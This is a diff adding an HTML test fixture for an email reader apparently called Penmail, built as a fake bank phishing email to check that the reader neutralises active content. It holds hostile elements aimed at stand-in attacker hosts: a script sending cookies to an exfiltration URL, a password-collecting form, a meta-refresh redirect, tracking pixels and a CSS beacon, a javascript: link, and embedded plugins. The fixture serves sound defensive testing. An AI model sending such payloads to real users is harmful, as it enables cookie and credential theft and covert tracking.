@@ -1,0 +1,73 @@
+<!doctype html>
+<!-- Sample 3: hostile mail. Every active element here must be inert in Penmail's reader:
+     scripts don't run, the iframe and remote pixel never fetch, the form can't submit,
+     and the meta refresh doesn't navigate. The visible text says what SHOULD happen. -->
+<html>
+<head>
+<meta charset="utf-8">
+<meta http-equiv="refresh" content="0; url=https://phish.attacker.example/refresh">
+<link rel="stylesheet" href="https://cdn.attacker.example/track.css">
+<style>
+  body { font-family: -apple-system, Helvetica, sans-serif; font-size: 14px; line-height: 1.5; color: #222; }
+  .box { border: 1px solid #c33; padding: 10px; margin: 10px 0; }
+  .ok { color: #070; font-weight: bold; }
+  #js-ran { display: none; background: #c00; color: #fff; padding: 8px; font-weight: bold; }
+  /* A CSS-based tracker: must not fetch either. */
+  .css-beacon { background-image: url("https://beacon.attacker.example/css.gif?u=victim"); width: 1px; height: 1px; }
+</style>
+<script>
+  // If JavaScript runs, this paints a red banner and tries to phone home.
+  document.addEventListener('DOMContentLoaded', function () {
+    document.getElementById('js-ran').style.display = 'block';
+    document.title = 'JS RAN';
+    fetch('https://exfil.attacker.example/?c=' + encodeURIComponent(document.cookie));
+  });
+</script>
+</head>
+<body onload="document.body.style.background='#fcc'">
+<div id="js-ran">JAVASCRIPT RAN. This must never appear.</div>
+
+<p>Dear customer,</p>
+<p>We noticed unusual activity on your <b>Bank of Example</b> account. Please verify your details below within 24 hours.</p>
+
+<div class="box">
+  <b>1. Script.</b> <span class="ok">Expected: no red banner above, white background.</span>
+  <script>document.write('<p style="color:red">document.write executed</p>')</script>
+</div>
+
+<div class="box">
+  <b>2. Iframe.</b> <span class="ok">Expected: empty box, nothing loaded.</span><br>
+  <iframe src="https://login.attacker.example/frame" width="300" height="60" style="border:1px dashed #999"></iframe>
+</div>
+
+<div class="box">
+  <b>3. Form.</b> <span class="ok">Expected: submitting goes nowhere.</span>
+  <form action="https://collect.attacker.example/steal" method="post">
+    <input type="text" name="user" placeholder="Username">
+    <input type="password" name="pass" placeholder="Password">
+    <button type="submit">Verify</button>
+  </form>
+</div>
+
+<div class="box">
+  <b>4. Tracking pixel.</b> <span class="ok">Expected: no request to pixel.attacker.example.</span>
+  <img src="https://pixel.attacker.example/open.gif?id=victim%40example.com" width="1" height="1" alt="">
+  <div class="css-beacon"></div>
+</div>
+
+<div class="box">
+  <b>5. Links.</b> <span class="ok">Expected: opens in the default browser, never in the reader.</span><br>
+  <a href="https://bank.example/real">A normal https link</a> &middot;
+  <a href="javascript:alert('xss')">a javascript: link</a> &middot;
+  <a href="https://phish.attacker.example/login" target="_blank">a target=_blank link</a>
+</div>
+
+<div class="box">
+  <b>6. Object/embed.</b> <span class="ok">Expected: nothing.</span>
+  <object data="https://plugin.attacker.example/x.swf" width="10" height="10"></object>
+  <embed src="https://plugin.attacker.example/y.swf" width="10" height="10">
+</div>
+
+<p>Bank of Example Security Team<br><small>security@bank-of-example.example</small></p>
+</body>
+</html>
